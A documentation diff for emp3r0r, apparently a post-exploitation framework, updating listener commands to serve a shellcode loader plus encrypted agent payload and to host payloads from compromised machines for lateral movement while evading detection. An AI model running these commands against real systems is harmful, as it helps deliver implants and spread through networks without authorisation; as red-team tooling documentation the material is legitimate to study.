@@ -40,16 +40,16 @@ If you installed emp3r0r using `build.sh --install`, the listener is available a
 
 ```bash
 # HTTP listener (default)
-emp3r0r-listener --stager /path/to/agent --port 8080 --key my_secret_key --type http
+emp3r0r-listener --stager /path/to/agent --loader /path/to/loader.bin --port 8080 --key my_secret_key --type http
 
 # HTTP listener with explicit Stage 1 loader prepend (shellcode_stager)
 emp3r0r-listener --stager /path/to/agent --loader /path/to/loader.bin --port 8080 --key my_secret_key --type http
 
 # TCP listener
-emp3r0r-listener --stager /path/to/agent --port 8080 --key my_secret_key --type tcp
+emp3r0r-listener --stager /path/to/agent --loader /path/to/loader.bin --port 8080 --key my_secret_key --type tcp
 
 # UDP listener
-emp3r0r-listener --stager /path/to/agent --port 8080 --key my_secret_key --type udp
+emp3r0r-listener --stager /path/to/agent --loader /path/to/loader.bin --port 8080 --key my_secret_key --type udp
 ```
 
 Otherwise, you can compile it manually:
@@ -57,7 +57,7 @@ Otherwise, you can compile it manually:
 ```bash
 cd core/cmd/listener
 go build -o listener
-./listener --stager /path/to/agent --port 8080 --key my_secret_key --type http
+./listener --stager /path/to/agent --loader /path/to/loader.bin --port 8080 --key my_secret_key --type http
 ```
 
 For shellcode multi-stage delivery, set `EMP3R0R_STAGE1_LOADER=/path/to/loader.bin` (or use `--loader` in standalone listener) so the served blob is `loader.bin + encrypted/compressed payload`.
@@ -69,7 +69,7 @@ For shellcode multi-stage delivery, set `EMP3R0R_STAGE1_LOADER=/path/to/loader.b
 From the emp3r0r console, run the listener on a compromised agent:
 
 ```bash
-listener --listener http_aes_compressed --port 8080 --payload /tmp/agent --compression on --passphrase my_secret_key
+listener --action start --stager /tmp/agent --loader /tmp/loader.bin --port 8080 --key my_secret_key --type http
 ```
 
 This enables lateral movement by hosting payloads directly from compromised machines, reducing detection and improving delivery speed.
